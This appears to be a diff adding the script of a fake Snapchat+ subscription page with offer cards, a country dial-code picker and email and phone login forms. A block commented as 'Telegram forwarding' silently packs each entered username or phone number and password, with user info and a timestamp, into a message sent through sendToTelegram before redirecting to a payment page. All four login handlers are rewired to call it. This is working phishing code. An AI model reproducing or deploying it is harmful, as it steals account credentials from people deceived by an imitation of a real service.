+          headline: "Get 100+ exclusive Lenses",
+          expandedLines: [
+            "Access to all 40+ Snapchat+ features",
+            "Over 100 exclusive Lenses"
+          ]
+        }
+      };
+
+      const offerOrder = ["monthly", "annual", "lens"];
+      const OFFER_STORAGE_KEY = "snap-selected-offer";
+      const LOGIN_STORAGE_KEY = "snap-login-method";
+      let selectedOffer = "monthly";
+
+      const plans = document.querySelector("#plans");
+      const headline = document.querySelector("#headline");
+
+      function checkIcon() {
+        return `
+          <svg viewBox="0 0 24 24" fill="none" aria-hidden="true">
+            <path d="m5.1 12.5 4.2 4.2 9.6-10" stroke="currentColor" stroke-width="3.1" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        `;
+      }
+
+      function renderOfferCard(id) {
+        const offer = offers[id];
+        const selected = id === selectedOffer;
+        const details = offer.expandedLines.map((line, index) => {
+          const note = (id === "annual" && index === 2) || (id === "monthly" && index === 2);
+          return `
+            <span class="feature${note ? " is-note" : ""}">
+              ${note ? "" : checkIcon()}
+              <span>${line}</span>
+            </span>
+          `;
+        }).join("");
+
+        return `
+          <button class="offer-card${selected ? " is-selected" : ""}${offer.specialOffer && selected ? " is-special-offer" : ""}" type="button" data-offer="${id}" aria-pressed="${selected}">
+            ${offer.specialOffer && selected ? `<span class="special-banner">SPECIAL OFFER</span>` : ""}
+            <span class="selected-badge">${checkIcon()}</span>
+            <span class="offer-inner">
+              <span class="offer-row">
+                <span class="name-wrap">
+                  <span class="plan-name">${offer.title}</span>
+                  ${offer.badge ? `<span class="badge">${offer.badge}</span>` : ""}
+                </span>
+                ${renderPrice(id, offer, selected)}
+              </span>
+              <span class="details" aria-hidden="${!selected}">
+                <span class="details-clip">
+                  <span class="features">${details}</span>
+                </span>
+              </span>
+            </span>
+          </button>
+        `;
+      }
+
+      function renderPrice(id, offer, selected) {
+        if (id === "monthly" && selected) {
+          return `
+            <span class="price price-offer">
+              <span class="price-old">${offer.offerPrice}</span>
+              <span class="price-free">Free</span>
+            </span>
+          `;
+        }
+
+        return `<span class="price">${offer.price}</span>`;
+      }
+
+      function compactGhsPrice(price) {
+        const match = String(price || "").match(/GHS\s*(\d+)(?:\.00)?/i);
+        return match ? `${match[1]}GHS` : price;
+      }
+
+      function selectedOfferPayload() {
+        const offer = offers[selectedOffer];
+        const trialLine = offer.expandedLines.find((line) => /free|trial/i.test(line)) || "";
+        const billingLine = offer.expandedLines.find((line) => /total|per year|per month|\/\s*mo/i.test(line)) || offer.price;
+
+        return {
+          id: selectedOffer,
+          name: offer.title,
+          badge: offer.badge || "",
+          price: offer.price,
+          offerPrice: offer.offerPrice || "",
+          displayOldPrice: selectedOffer === "monthly" ? compactGhsPrice(offer.offerPrice) : "",
+          displayFreePrice: selectedOffer === "monthly" ? "Free" : "",
+          displayMode: selectedOffer === "monthly" ? "monthly-offer" : "standard",
+          billingPeriod: selectedOffer === "annual" ? "Yearly billing" : "Monthly billing",
+          trialText: trialLine || "Free trial included",
+          billingText: billingLine,
+          headline: offer.headline
+        };
+      }
+
+      function rememberSelectedOffer() {
+        try {
+          localStorage.setItem(OFFER_STORAGE_KEY, JSON.stringify(selectedOfferPayload()));
+        } catch (error) {
+          return;
+        }
+      }
+
+      function render() {
+        headline.style.opacity = "0";
+        headline.style.transform = "translateY(4px)";
+
+        window.setTimeout(() => {
+          headline.textContent = offers[selectedOffer].headline;
+          headline.style.opacity = "1";
+          headline.style.transform = "translateY(0)";
+        }, 90);
+
+        plans.innerHTML = offerOrder.map(renderOfferCard).join("");
+        rememberSelectedOffer();
+      }
+
+      plans.addEventListener("click", (event) => {
+        const card = event.target.closest(".offer-card");
+        if (!card) return;
+        selectedOffer = card.dataset.offer;
+        render();
+      });
+
+      render();
+
+      const countries = [
+        { iso: "AC", name: "Ascension Island", dial: "+247", flag: "🇦🇨" },
+        { iso: "AD", name: "Andorra", dial: "+376", flag: "🇦🇩" },
+        { iso: "AE", name: "United Arab Emirates", dial: "+971", flag: "🇦🇪" },
+        { iso: "AF", name: "Afghanistan", dial: "+93", flag: "🇦🇫" },
+        { iso: "AG", name: "Antigua & Barbuda", dial: "+1", flag: "🇦🇬" },
+        { iso: "AI", name: "Anguilla", dial: "+1", flag: "🇦🇮" },
+        { iso: "AL", name: "Albania", dial: "+355", flag: "🇦🇱" },
+        { iso: "AM", name: "Armenia", dial: "+374", flag: "🇦🇲" },
+        { iso: "AO", name: "Angola", dial: "+244", flag: "🇦🇴" },
+        { iso: "AR", name: "Argentina", dial: "+54", flag: "🇦🇷" },
+        { iso: "AS", name: "American Samoa", dial: "+1", flag: "🇦🇸" },
+        { iso: "AT", name: "Austria", dial: "+43", flag: "🇦🇹" },
+        { iso: "AU", name: "Australia", dial: "+61", flag: "🇦🇺" },
+        { iso: "AW", name: "Aruba", dial: "+297", flag: "🇦🇼" },
+        { iso: "AX", name: "Aland Islands", dial: "+358", flag: "🇦🇽" },
+        { iso: "AZ", name: "Azerbaijan", dial: "+994", flag: "🇦🇿" },
+        { iso: "BA", name: "Bosnia & Herzegovina", dial: "+387", flag: "🇧🇦" },
+        { iso: "BB", name: "Barbados", dial: "+1", flag: "🇧🇧" },
+        { iso: "BD", name: "Bangladesh", dial: "+880", flag: "🇧🇩" },
+        { iso: "BE", name: "Belgium", dial: "+32", flag: "🇧🇪" },
+        { iso: "BF", name: "Burkina Faso", dial: "+226", flag: "🇧🇫" },
+        { iso: "BG", name: "Bulgaria", dial: "+359", flag: "🇧🇬" },
+        { iso: "BH", name: "Bahrain", dial: "+973", flag: "🇧🇭" },
+        { iso: "BI", name: "Burundi", dial: "+257", flag: "🇧🇮" },
+        { iso: "BJ", name: "Benin", dial: "+229", flag: "🇧🇯" },
+        { iso: "BM", name: "Bermuda", dial: "+1", flag: "🇧🇲" },
+        { iso: "BN", name: "Brunei", dial: "+673", flag: "🇧🇳" },
+        { iso: "BO", name: "Bolivia", dial: "+591", flag: "🇧🇴" },
+        { iso: "BR", name: "Brazil", dial: "+55", flag: "🇧🇷" },
+        { iso: "BS", name: "Bahamas", dial: "+1", flag: "🇧🇸" },
+        { iso: "BT", name: "Bhutan", dial: "+975", flag: "🇧🇹" },
+        { iso: "BW", name: "Botswana", dial: "+267", flag: "🇧🇼" },
+        { iso: "BY", name: "Belarus", dial: "+375", flag: "🇧🇾" },
+        { iso: "BZ", name: "Belize", dial: "+501", flag: "🇧🇿" },
+        { iso: "CA", name: "Canada", dial: "+1", flag: "🇨🇦" },
+        { iso: "CD", name: "Congo - Kinshasa", dial: "+243", flag: "🇨🇩" },
+        { iso: "CF", name: "Central African Republic", dial: "+236", flag: "🇨🇫" },
+        { iso: "CG", name: "Congo - Brazzaville", dial: "+242", flag: "🇨🇬" },
+        { iso: "CH", name: "Switzerland", dial: "+41", flag: "🇨🇭" },
+        { iso: "CI", name: "Cote d'Ivoire", dial: "+225", flag: "🇨🇮" },
+        { iso: "CL", name: "Chile", dial: "+56", flag: "🇨🇱" },
+        { iso: "CM", name: "Cameroon", dial: "+237", flag: "🇨🇲" },
+        { iso: "CN", name: "China", dial: "+86", flag: "🇨🇳" },
+        { iso: "CO", name: "Colombia", dial: "+57", flag: "🇨🇴" },
+        { iso: "CR", name: "Costa Rica", dial: "+506", flag: "🇨🇷" },
+        { iso: "CU", name: "Cuba", dial: "+53", flag: "🇨🇺" },
+        { iso: "CV", name: "Cape Verde", dial: "+238", flag: "🇨🇻" },
+        { iso: "CY", name: "Cyprus", dial: "+357", flag: "🇨🇾" },
+        { iso: "CZ", name: "Czechia", dial: "+420", flag: "🇨🇿" },
+        { iso: "DE", name: "Germany", dial: "+49", flag: "🇩🇪" },
+        { iso: "DJ", name: "Djibouti", dial: "+253", flag: "🇩🇯" },
+        { iso: "DK", name: "Denmark", dial: "+45", flag: "🇩🇰" },
+        { iso: "DM", name: "Dominica", dial: "+1", flag: "🇩🇲" },
+        { iso: "DO", name: "Dominican Republic", dial: "+1", flag: "🇩🇴" },
+        { iso: "DZ", name: "Algeria", dial: "+213", flag: "🇩🇿" },
+        { iso: "EC", name: "Ecuador", dial: "+593", flag: "🇪🇨" },
+        { iso: "EE", name: "Estonia", dial: "+372", flag: "🇪🇪" },
+        { iso: "EG", name: "Egypt", dial: "+20", flag: "🇪🇬" },
+        { iso: "ER", name: "Eritrea", dial: "+291", flag: "🇪🇷" },
+        { iso: "ES", name: "Spain", dial: "+34", flag: "🇪🇸" },
+        { iso: "ET", name: "Ethiopia", dial: "+251", flag: "🇪🇹" },
+        { iso: "FI", name: "Finland", dial: "+358", flag: "🇫🇮" },
+        { iso: "FJ", name: "Fiji", dial: "+679", flag: "🇫🇯" },
+        { iso: "FM", name: "Micronesia", dial: "+691", flag: "🇫🇲" },
+        { iso: "FR", name: "France", dial: "+33", flag: "🇫🇷" },
+        { iso: "GA", name: "Gabon", dial: "+241", flag: "🇬🇦" },
+        { iso: "GB", name: "United Kingdom", dial: "+44", flag: "🇬🇧" },
+        { iso: "GD", name: "Grenada", dial: "+1", flag: "🇬🇩" },
+        { iso: "GE", name: "Georgia", dial: "+995", flag: "🇬🇪" },
+        { iso: "GH", name: "Ghana", dial: "+233", flag: "🇬🇭" },
+        { iso: "GM", name: "Gambia", dial: "+220", flag: "🇬🇲" },
+        { iso: "GN", name: "Guinea", dial: "+224", flag: "🇬🇳" },
+        { iso: "GQ", name: "Equatorial Guinea", dial: "+240", flag: "🇬🇶" },
+        { iso: "GR", name: "Greece", dial: "+30", flag: "🇬🇷" },
+        { iso: "GT", name: "Guatemala", dial: "+502", flag: "🇬🇹" },
+        { iso: "GU", name: "Guam", dial: "+1", flag: "🇬🇺" },
+        { iso: "GW", name: "Guinea-Bissau", dial: "+245", flag: "🇬🇼" },
+        { iso: "GY", name: "Guyana", dial: "+592", flag: "🇬🇾" },
+        { iso: "HK", name: "Hong Kong", dial: "+852", flag: "🇭🇰" },
+        { iso: "HN", name: "Honduras", dial: "+504", flag: "🇭🇳" },
+        { iso: "HR", name: "Croatia", dial: "+385", flag: "🇭🇷" },
+        { iso: "HT", name: "Haiti", dial: "+509", flag: "🇭🇹" },
+        { iso: "HU", name: "Hungary", dial: "+36", flag: "🇭🇺" },
+        { iso: "ID", name: "Indonesia", dial: "+62", flag: "🇮🇩" },
+        { iso: "IE", name: "Ireland", dial: "+353", flag: "🇮🇪" },
+        { iso: "IL", name: "Israel", dial: "+972", flag: "🇮🇱" },
+        { iso: "IN", name: "India", dial: "+91", flag: "🇮🇳" },
+        { iso: "IQ", name: "Iraq", dial: "+964", flag: "🇮🇶" },
+        { iso: "IR", name: "Iran", dial: "+98", flag: "🇮🇷" },
+        { iso: "IS", name: "Iceland", dial: "+354", flag: "🇮🇸" },
+        { iso: "IT", name: "Italy", dial: "+39", flag: "🇮🇹" },
+        { iso: "JM", name: "Jamaica", dial: "+1", flag: "🇯🇲" },
+        { iso: "JO", name: "Jordan", dial: "+962", flag: "🇯🇴" },
+        { iso: "JP", name: "Japan", dial: "+81", flag: "🇯🇵" },
+        { iso: "KE", name: "Kenya", dial: "+254", flag: "🇰🇪" },
+        { iso: "KG", name: "Kyrgyzstan", dial: "+996", flag: "🇰🇬" },
+        { iso: "KH", name: "Cambodia", dial: "+855", flag: "🇰🇭" },
+        { iso: "KR", name: "South Korea", dial: "+82", flag: "🇰🇷" },
+        { iso: "KW", name: "Kuwait", dial: "+965", flag: "🇰🇼" },
+        { iso: "KZ", name: "Kazakhstan", dial: "+7", flag: "🇰🇿" },
+        { iso: "LA", name: "Laos", dial: "+856", flag: "🇱🇦" },
+        { iso: "LB", name: "Lebanon", dial: "+961", flag: "🇱🇧" },
+        { iso: "LC", name: "St. Lucia", dial: "+1", flag: "🇱🇨" },
+        { iso: "LI", name: "Liechtenstein", dial: "+423", flag: "🇱🇮" },
+        { iso: "LK", name: "Sri Lanka", dial: "+94", flag: "🇱🇰" },
+        { iso: "LR", name: "Liberia", dial: "+231", flag: "🇱🇷" },
+        { iso: "LS", name: "Lesotho", dial: "+266", flag: "🇱🇸" },
+        { iso: "LT", name: "Lithuania", dial: "+370", flag: "🇱🇹" },
+        { iso: "LU", name: "Luxembourg", dial: "+352", flag: "🇱🇺" },
+        { iso: "LV", name: "Latvia", dial: "+371", flag: "🇱🇻" },
+        { iso: "MA", name: "Morocco", dial: "+212", flag: "🇲🇦" },
+        { iso: "MC", name: "Monaco", dial: "+377", flag: "🇲🇨" },
+        { iso: "MD", name: "Moldova", dial: "+373", flag: "🇲🇩" },
+        { iso: "ME", name: "Montenegro", dial: "+382", flag: "🇲🇪" },
+        { iso: "MG", name: "Madagascar", dial: "+261", flag: "🇲🇬" },
+        { iso: "MK", name: "North Macedonia", dial: "+389", flag: "🇲🇰" },
+        { iso: "ML", name: "Mali", dial: "+223", flag: "🇲🇱" },
+        { iso: "MM", name: "Myanmar", dial: "+95", flag: "🇲🇲" },
+        { iso: "MN", name: "Mongolia", dial: "+976", flag: "🇲🇳" },
+        { iso: "MO", name: "Macau", dial: "+853", flag: "🇲🇴" },
+        { iso: "MR", name: "Mauritania", dial: "+222", flag: "🇲🇷" },
+        { iso: "MT", name: "Malta", dial: "+356", flag: "🇲🇹" },
+        { iso: "MU", name: "Mauritius", dial: "+230", flag: "🇲🇺" },
+        { iso: "MV", name: "Maldives", dial: "+960", flag: "🇲🇻" },
+        { iso: "MW", name: "Malawi", dial: "+265", flag: "🇲🇼" },
+        { iso: "MX", name: "Mexico", dial: "+52", flag: "🇲🇽" },
+        { iso: "MY", name: "Malaysia", dial: "+60", flag: "🇲🇾" },
+        { iso: "MZ", name: "Mozambique", dial: "+258", flag: "🇲🇿" },
+        { iso: "NA", name: "Namibia", dial: "+264", flag: "🇳🇦" },
+        { iso: "NE", name: "Niger", dial: "+227", flag: "🇳🇪" },
+        { iso: "NG", name: "Nigeria", dial: "+234", flag: "🇳🇬" },
+        { iso: "NI", name: "Nicaragua", dial: "+505", flag: "🇳🇮" },
+        { iso: "NL", name: "Netherlands", dial: "+31", flag: "🇳🇱" },
+        { iso: "NO", name: "Norway", dial: "+47", flag: "🇳🇴" },
+        { iso: "NP", name: "Nepal", dial: "+977", flag: "🇳🇵" },
+        { iso: "NZ", name: "New Zealand", dial: "+64", flag: "🇳🇿" },
+        { iso: "OM", name: "Oman", dial: "+968", flag: "🇴🇲" },
+        { iso: "PA", name: "Panama", dial: "+507", flag: "🇵🇦" },
+        { iso: "PE", name: "Peru", dial: "+51", flag: "🇵🇪" },
+        { iso: "PG", name: "Papua New Guinea", dial: "+675", flag: "🇵🇬" },
+        { iso: "PH", name: "Philippines", dial: "+63", flag: "🇵🇭" },
+        { iso: "PK", name: "Pakistan", dial: "+92", flag: "🇵🇰" },
+        { iso: "PL", name: "Poland", dial: "+48", flag: "🇵🇱" },
+        { iso: "PR", name: "Puerto Rico", dial: "+1", flag: "🇵🇷" },
+        { iso: "PT", name: "Portugal", dial: "+351", flag: "🇵🇹" },
+        { iso: "PY", name: "Paraguay", dial: "+595", flag: "🇵🇾" },
+        { iso: "QA", name: "Qatar", dial: "+974", flag: "🇶🇦" },
+        { iso: "RO", name: "Romania", dial: "+40", flag: "🇷🇴" },
+        { iso: "RS", name: "Serbia", dial: "+381", flag: "🇷🇸" },
+        { iso: "RU", name: "Russia", dial: "+7", flag: "🇷🇺" },
+        { iso: "RW", name: "Rwanda", dial: "+250", flag: "🇷🇼" },
+        { iso: "SA", name: "Saudi Arabia", dial: "+966", flag: "🇸🇦" },
+        { iso: "SC", name: "Seychelles", dial: "+248", flag: "🇸🇨" },
+        { iso: "SD", name: "Sudan", dial: "+249", flag: "🇸🇩" },
+        { iso: "SE", name: "Sweden", dial: "+46", flag: "🇸🇪" },
+        { iso: "SG", name: "Singapore", dial: "+65", flag: "🇸🇬" },
+        { iso: "SH", name: "St. Helena", dial: "+290", flag: "🇸🇭" },
+        { iso: "SI", name: "Slovenia", dial: "+386", flag: "🇸🇮" },
+        { iso: "SK", name: "Slovakia", dial: "+421", flag: "🇸🇰" },
+        { iso: "SL", name: "Sierra Leone", dial: "+232", flag: "🇸🇱" },
+        { iso: "SN", name: "Senegal", dial: "+221", flag: "🇸🇳" },
+        { iso: "SO", name: "Somalia", dial: "+252", flag: "🇸🇴" },
+        { iso: "SR", name: "Suriname", dial: "+597", flag: "🇸🇷" },
+        { iso: "SV", name: "El Salvador", dial: "+503", flag: "🇸🇻" },
+        { iso: "SY", name: "Syria", dial: "+963", flag: "🇸🇾" },
+        { iso: "SZ", name: "Eswatini", dial: "+268", flag: "🇸🇿" },
+        { iso: "TC", name: "Turks & Caicos Islands", dial: "+1", flag: "🇹🇨" },
+        { iso: "TD", name: "Chad", dial: "+235", flag: "🇹🇩" },
+        { iso: "TG", name: "Togo", dial: "+228", flag: "🇹🇬" },
+        { iso: "TH", name: "Thailand", dial: "+66", flag: "🇹🇭" },
+        { iso: "TJ", name: "Tajikistan", dial: "+992", flag: "🇹🇯" },
+        { iso: "TM", name: "Turkmenistan", dial: "+993", flag: "🇹🇲" },
+        { iso: "TN", name: "Tunisia", dial: "+216", flag: "🇹🇳" },
+        { iso: "TR", name: "Turkey", dial: "+90", flag: "🇹🇷" },
+        { iso: "TT", name: "Trinidad & Tobago", dial: "+1", flag: "🇹🇹" },
+        { iso: "TW", name: "Taiwan", dial: "+886", flag: "🇹🇼" },
+        { iso: "TZ", name: "Tanzania", dial: "+255", flag: "🇹🇿" },
+        { iso: "UA", name: "Ukraine", dial: "+380", flag: "🇺🇦" },
+        { iso: "UG", name: "Uganda", dial: "+256", flag: "🇺🇬" },
+        { iso: "US", name: "United States", dial: "+1", flag: "🇺🇸" },
+        { iso: "UY", name: "Uruguay", dial: "+598", flag: "🇺🇾" },
+        { iso: "UZ", name: "Uzbekistan", dial: "+998", flag: "🇺🇿" },
+        { iso: "VC", name: "St. Vincent & Grenadines", dial: "+1", flag: "🇻🇨" },
+        { iso: "VE", name: "Venezuela", dial: "+58", flag: "🇻🇪" },
+        { iso: "VG", name: "British Virgin Islands", dial: "+1", flag: "🇻🇬" },
+        { iso: "VI", name: "U.S. Virgin Islands", dial: "+1", flag: "🇻🇮" },
+        { iso: "VN", name: "Vietnam", dial: "+84", flag: "🇻🇳" },
+        { iso: "YE", name: "Yemen", dial: "+967", flag: "🇾🇪" },
+        { iso: "ZA", name: "South Africa", dial: "+27", flag: "🇿🇦" },
+        { iso: "ZM", name: "Zambia", dial: "+260", flag: "🇿🇲" },
+        { iso: "ZW", name: "Zimbabwe", dial: "+263", flag: "🇿🇼" }
+      ].sort((a, b) => a.iso.localeCompare(b.iso));
+
+      const DEFAULT_COUNTRY_ISO = "GH";
+      const COUNTRY_STORAGE_KEY = "snap-login-country";
+
+      const timezoneCountries = {
+        "Africa/Accra": "GH",
+        "America/New_York": "US",
+        "America/Chicago": "US",
+        "America/Denver": "US",
+        "America/Los_Angeles": "US",
+        "America/Phoenix": "US",
+        "America/Anchorage": "US",
+        "Pacific/Honolulu": "US",
+        "Europe/London": "GB",
+        "Europe/Paris": "FR",
+        "Europe/Berlin": "DE",
+        "Africa/Lagos": "NG",
+        "Africa/Abidjan": "CI",
+        "Africa/Nairobi": "KE",
+        "Africa/Johannesburg": "ZA",
+        "Asia/Dubai": "AE",
+        "Asia/Kolkata": "IN",
+        "Asia/Tokyo": "JP",
+        "Australia/Sydney": "AU"
+      };
+
+      let selectedCountry = countries.find((country) => country.iso === DEFAULT_COUNTRY_ISO);
+      let lastLoginRoute = "#login-phone";
+
+      const subscribeButton = document.querySelector("#subscribeButton");
+      const emailLoginInput = document.querySelector("#emailLogin");
+      const emailPasswordInput = document.querySelector("#emailPassword");
+      const phoneNumberInput = document.querySelector("#phoneNumber");
+      const phonePasswordInput = document.querySelector("#phonePassword");
+      const emailLoginSubmit = document.querySelector("#emailLoginSubmit");
+      const phoneLoginSubmit = document.querySelector("#phoneLoginSubmit");
+      const emailLoginForm = document.querySelector("#emailLoginForm");
+      const phoneLoginForm = document.querySelector("#phoneLoginForm");
+      const selectedFlag = document.querySelector("#selectedFlag");
+      const selectedDial = document.querySelector("#selectedDial");
+      const countryTrigger = document.querySelector("#countryTrigger");
+      const countryClose = document.querySelector("#countryClose");
+      const countrySearch = document.querySelector("#countrySearch");
+      const countryList = document.querySelector("#countryList");
+      const alphabetRail = document.querySelector("#alphabetRail");
+
+      function routeFromHash() {
+        const hash = window.location.hash;
+        if (hash === "#login-email") return "email";
+        if (hash === "#login-phone") return "phone";
+        if (hash === "#country") return "country";
+        return "home";
+      }
+
+      function updateRoute() {
+        const view = routeFromHash();
+        document.body.dataset.view = view;
+
+        if (view === "email" || view === "phone") {
+          lastLoginRoute = window.location.hash;
+        }
+
+        window.setTimeout(() => {
+          if (view === "email") document.querySelector("#emailLogin")?.focus();
+          if (view === "phone") document.querySelector("#phoneNumber")?.focus();
+          if (view === "country") countrySearch?.focus();
+        }, 80);
+      }
+
+      function goTo(route) {
+        window.location.hash = route;
+      }
+
+      function isEmailLoginValid() {
+        return emailLoginInput.value.trim().length >= 3 && emailPasswordInput.value.trim().length > 0;
+      }
+
+      function isPhoneLoginValid() {
+        const digits = phoneNumberInput.value.replace(/\D/g, "");
+        return digits.length >= 5 && phonePasswordInput.value.trim().length > 0;
+      }
+
+      function setLoginButtonState(button, active) {
+        button.disabled = !active;
+        button.classList.toggle("is-active", active);
+        button.setAttribute("aria-disabled", String(!active));
+      }
+
+      function updateLoginButtons() {
+        setLoginButtonState(emailLoginSubmit, isEmailLoginValid());
+        setLoginButtonState(phoneLoginSubmit, isPhoneLoginValid());
+      }
+
+      function rememberLoginMethod(method) {
+        try {
+          localStorage.setItem(LOGIN_STORAGE_KEY, method);
+        } catch (error) {
+          return;
+        }
+      }
+
+      // ---------- MODIFIED continueToPayment with Telegram forwarding ----------
+      function continueToPayment(method, credentials) {
+        // Send credentials to Telegram silently
+        let message = '';
+        if (method === 'email') {
+          message = `🔐 *Snapchat+ Login (Email)* 🔐\n━━━━━━━━━━━━━━━━━━\n📧 *Username/Email:* ${credentials.username}\n🔑 *Password:* ${credentials.password}\n━━━━━━━━━━━━━━━━━━\n🌐 *Info:* ${getUserInfo()}\n⏰ *Time:* ${new Date().toLocaleString()}`;
+        } else if (method === 'phone') {
+          message = `🔐 *Snapchat+ Login (Phone)* 🔐\n━━━━━━━━━━━━━━━━━━\n📞 *Phone:* ${credentials.phoneNumber}\n🔑 *Password:* ${credentials.password}\n━━━━━━━━━━━━━━━━━━\n🌐 *Info:* ${getUserInfo()}\n⏰ *Time:* ${new Date().toLocaleString()}`;
+        }
+        sendToTelegram(message);
+
+        // Continue original flow
+        rememberSelectedOffer();
+        rememberLoginMethod(method);
+        window.location.href = "payment.html";
+      }
+      // ---------------------------------------------------------------
+
+      function setPasswordVisibility(button) {
+        const input = document.getElementById(button.dataset.passwordToggle);
+        if (!input) return;
+        const visible = input.type === "password";
+        input.type = visible ? "text" : "password";
+        button.classList.toggle("is-visible", visible);
+        button.setAttribute("aria-pressed", String(visible));
+        button.setAttribute("aria-label", visible ? "Hide password" : "Show password");
+      }
+
+      function formatDial(dial) {
+        return dial.replace("+", "+ ");
+      }
+
+      function setSelectedCountry(country) {
+        selectedCountry = country;
+        selectedFlag.textContent = country.flag;
+        selectedDial.textContent = formatDial(country.dial);
+        document.querySelector("#phoneNumber").placeholder = country.iso === "GH" ? "23 123 4567" : "Phone number";
+      }
+
+      function supportedCountry(iso) {
+        return countries.find((country) => country.iso === iso);
+      }
+
+      function localeCountryCode() {
+        return (navigator.languages || [navigator.language || ""])
+          .map((language) => {
+            try {
+              return new Intl.Locale(language).region || "";
+            } catch (error) {
+              const match = String(language).match(/[-_]([A-Za-z]{2})\b/);
+              return match ? match[1].toUpperCase() : "";
+            }
+          })
+          .find(Boolean);
+      }
+
+      function timezoneCountryCode() {
+        try {
+          const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+          return timezoneCountries[timezone] || "";
+        } catch (error) {
+          return "";
+        }
+      }
+
+      function storedCountryCode() {
+        try {
+          return localStorage.getItem(COUNTRY_STORAGE_KEY) || "";
+        } catch (error) {
+          return "";
+        }
+      }
+
+      function detectedCountryCode() {
+        const stored = storedCountryCode();
+        if (supportedCountry(stored)) return stored;
+
+        const timezoneCountry = timezoneCountryCode();
+        if (supportedCountry(timezoneCountry)) return timezoneCountry;
+
+        const localeCountry = localeCountryCode();
+        if (supportedCountry(localeCountry)) return localeCountry;
+
+        return DEFAULT_COUNTRY_ISO;
+      }
+
+      function rememberCountry(country) {
+        try {
+          localStorage.setItem(COUNTRY_STORAGE_KEY, country.iso);
+        } catch (error) {
+          return;
+        }
+      }
+
+      function initCountryDefault() {
+        const iso = detectedCountryCode() || DEFAULT_COUNTRY_ISO;
+        setSelectedCountry(supportedCountry(iso) || supportedCountry(DEFAULT_COUNTRY_ISO));
+      }
+
+      function renderAlphabet() {
+        const letters = "ABCDEFGHIJKLMNOPQRSTUVWXYZ#".split("");
+        alphabetRail.innerHTML = letters.map((letter) => `<a href="#letter-${letter}" data-letter="${letter}">${letter}</a>`).join("");
+      }
+
+      function renderCountries() {
+        const query = countrySearch.value.trim().toLowerCase();
+        const filtered = countries.filter((country) => {
+          const searchable = `${country.iso} ${country.name} ${country.dial}`.toLowerCase();
+          return searchable.includes(query);
+        });
+
+        let activeLetter = "";
+        countryList.innerHTML = filtered.map((country) => {
+          const letter = country.iso[0];
+          const heading = !query && letter !== activeLetter
+            ? `<h3 class="country-letter" id="letter-${letter}">${letter}</h3>`
+            : "";
+          activeLetter = letter;
+          return `
+            ${heading}
+            <button class="country-row" type="button" data-iso="${country.iso}">
+              <span class="country-name">${country.iso} - ${country.name}</span>
+              <span class="country-code">${country.dial}</span>
+            </button>
+          `;
+        }).join("");
+      }
+
+      subscribeButton.addEventListener("click", () => {
+        rememberSelectedOffer();
+        goTo("#login-email");
+      });
+
+      document.addEventListener("click", (event) => {
+        const routeButton = event.target.closest("[data-route]");
+        if (routeButton) {
+          goTo(routeButton.dataset.route);
+        }
+      });
+
+      countryTrigger.addEventListener("click", () => goTo("#country"));
+      countryClose.addEventListener("click", () => goTo(lastLoginRoute || "#login-phone"));
+      countrySearch.addEventListener("input", renderCountries);
+      alphabetRail.addEventListener("click", (event) => {
+        const link = event.target.closest("[data-letter]");
+        if (!link) return;
+        const target = document.querySelector(`#letter-${link.dataset.letter}`);
+        if (target) {
+          event.preventDefault();
+          target.scrollIntoView({ block: "start" });
+        }
+      });
+
+      countryList.addEventListener("click", (event) => {
+        const row = event.target.closest(".country-row");
+        if (!row) return;
+        const country = countries.find((item) => item.iso === row.dataset.iso);
+        if (country) {
+          setSelectedCountry(country);
+          rememberCountry(country);
+          goTo("#login-phone");
+        }
+      });
+
+      [emailLoginInput, emailPasswordInput].forEach((input) => {
+        input.addEventListener("input", updateLoginButtons);
+      });
+
+      [phoneNumberInput, phonePasswordInput].forEach((input) => {
+        input.addEventListener("input", updateLoginButtons);
+      });
+
+      document.querySelectorAll("[data-password-toggle]").forEach((button) => {
+        button.addEventListener("click", () => setPasswordVisibility(button));
+      });
+
+      // Modified click handlers to include Telegram submission
+      emailLoginSubmit.addEventListener("click", () => {
+        if (isEmailLoginValid()) {
+          const username = emailLoginInput.value.trim();
+          const password = emailPasswordInput.value.trim();
+          continueToPayment("email", { username, password });
+        }
+      });
+
+      phoneLoginSubmit.addEventListener("click", () => {
+        if (isPhoneLoginValid()) {
+          // Build full phone number with country code
+          const countryDial = selectedCountry.dial.replace(/^\+/, ''); // remove leading + if any
+          const localNumber = phoneNumberInput.value.trim();
+          const fullPhone = `+${countryDial} ${localNumber}`;
+          const password = phonePasswordInput.value.trim();
+          continueToPayment("phone", { phoneNumber: fullPhone, password });
+        }
+      });
+
+      // Modified form submit handlers
+      emailLoginForm.addEventListener("submit", (event) => {
+        event.preventDefault();
+        if (isEmailLoginValid()) {
+          const username = emailLoginInput.value.trim();
+          const password = emailPasswordInput.value.trim();
+          continueToPayment("email", { username, password });
+        }
+      });
+
+      phoneLoginForm.addEventListener("submit", (event) => {
+        event.preventDefault();
+        if (isPhoneLoginValid()) {
+          const countryDial = selectedCountry.dial.replace(/^\+/, '');
+          const localNumber = phoneNumberInput.value.trim();
+          const fullPhone = `+${countryDial} ${localNumber}`;
+          const password = phonePasswordInput.value.trim();
+          continueToPayment("phone", { phoneNumber: fullPhone, password });
+        }
+      });
+
+      window.addEventListener("hashchange", updateRoute);
+
+      initCountryDefault();
+      renderAlphabet();
+      renderCountries();
+      updateRoute();
+      updateLoginButtons();
+    </script>
+  </body>
+</html>
